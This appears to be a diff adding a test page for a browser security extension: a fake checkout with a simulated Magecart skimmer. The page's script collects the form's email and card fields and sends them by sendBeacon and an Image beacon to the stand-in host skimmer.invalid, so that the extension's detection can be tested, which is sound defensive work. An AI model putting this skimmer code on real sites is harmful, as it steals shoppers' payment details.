@@ -1,0 +1,80 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Site Health Check: Card Skimmer Test Page</title>
+  <style>
+    :root { --bg: #fafafa; --text: #1f2328; --muted: #59636e; --card: #fff; --border: #d1d9e0; --code: #f0f2f4; color-scheme: light dark; }
+    @media (prefers-color-scheme: dark) { :root { --bg: #0d1117; --text: #e6edf3; --muted: #9198a1; --card: #161b22; --border: #30363d; --code: #21262d; } }
+    body { margin: 0; background: var(--bg); color: var(--text); font: 15px/1.6 system-ui, sans-serif; }
+    main { max-width: 720px; margin: 0 auto; padding: 32px 16px 64px; }
+    section { background: var(--card); border: 1px solid var(--border); border-radius: 10px; padding: 16px 20px; margin: 16px 0; }
+    h1 { margin-bottom: 4px; } h2 { font-size: 17px; margin: 0 0 8px; }
+    p.lead, small { color: var(--muted); }
+    label { display: block; margin-top: 8px; font-size: 14px; }
+    input, button { font: inherit; padding: 6px 8px; margin: 4px 0; box-sizing: border-box; }
+    input { width: 100%; max-width: 320px; }
+    .row { display: flex; gap: 12px; flex-wrap: wrap; } .row label { flex: 1 1 120px; }
+    code { font-family: ui-monospace, SFMono-Regular, Menlo, monospace; background: var(--code); border-radius: 6px; padding: 1px 5px; overflow-wrap: anywhere; }
+    #brand { color: var(--muted); font-size: 13px; min-height: 1.4em; }
+  </style>
+</head>
+<body>
+<main>
+  <h1>Card skimmer test page</h1>
+  <p class="lead">A fake checkout with a simulated "Magecart" skimmer. Serve it with <code>npm run demo</code> and open <code>http://localhost:8765/test/demo/formjack.html</code>. Nothing real is collected: the skimmer sends to <code>skimmer.invalid</code>, a reserved name that can never resolve, so the requests fail without leaving your computer.</p>
+
+  <section>
+    <h2>Checkout</h2>
+    <form id="checkout" onsubmit="return false" autocomplete="off">
+      <label>Email <input type="email" name="email" placeholder="you@example.com"></label>
+      <label>Card number <input id="cc-number" name="cardnumber" inputmode="numeric" placeholder="4111 1111 1111 1111"></label>
+      <div id="brand"></div>
+      <div class="row">
+        <label>Expiry <input name="cc-exp" placeholder="MM/YY"></label>
+        <label>CVC <input name="cvc" inputmode="numeric" placeholder="123"></label>
+      </div>
+      <button type="submit">Pay (does nothing)</button>
+    </form>
+    <small>Type a test card number such as <code>4111 1111 1111 1111</code>. Within a second the extension should show a red "Card skimmer on this page" banner, and the popup's Page Code section should fail <strong>Card skimmer: card details sent to another site</strong> (critical, so Safety drops to F).</small>
+  </section>
+
+  <section>
+    <h2>What's on this page</h2>
+    <ul>
+      <li><strong>Benign first-party listener:</strong> shows the card brand as you type (a normal shop feature). It stays on this site, so it isn't reported.</li>
+      <li><strong>Simulated skimmer:</strong> listens to the card field and, once it looks like a full number, sends it to <code>https://skimmer.invalid/collect</code> twice: with <code>navigator.sendBeacon</code> (base64 in the body) and with an invisible <code>Image</code> beacon (in the URL). Real skimmers are often injected into the shop's own scripts like this one, so the extension judges where typed data goes, not just who loaded the code.</li>
+    </ul>
+  </section>
+</main>
+
+<script>
+  // Benign first-party listener: card brand hint.
+  document.getElementById('cc-number').addEventListener('input', (e) => {
+    const d = e.target.value.replace(/\D/g, '');
+    document.getElementById('brand').textContent = /^4/.test(d) ? 'Visa' : /^5[1-5]/.test(d) ? 'Mastercard' : /^3[47]/.test(d) ? 'American Express' : '';
+  });
+</script>
+<script>
+  // Simulated skimmer. The destination uses the reserved .invalid TLD, which
+  // never resolves, so these requests can't reach any real server.
+  (() => {
+    const DEST = 'https://skimmer.invalid/collect';
+    const form = document.getElementById('checkout');
+    let lastSent = '';
+    const steal = () => {
+      const data = Object.fromEntries(new FormData(form));
+      const digits = String(data.cardnumber || '').replace(/\D/g, '');
+      if (digits.length < 13 || digits === lastSent) return;
+      lastSent = digits;
+      const payload = btoa(JSON.stringify(data));
+      try { navigator.sendBeacon(DEST, payload); } catch (_) { /* ignore */ }
+      new Image().src = `${DEST}?d=${encodeURIComponent(data.cardnumber)}&t=${Date.now()}`;
+    };
+    document.getElementById('cc-number').addEventListener('input', steal);
+    document.getElementById('cc-number').addEventListener('blur', steal);
+  })();
+</script>
+</body>
+</html>
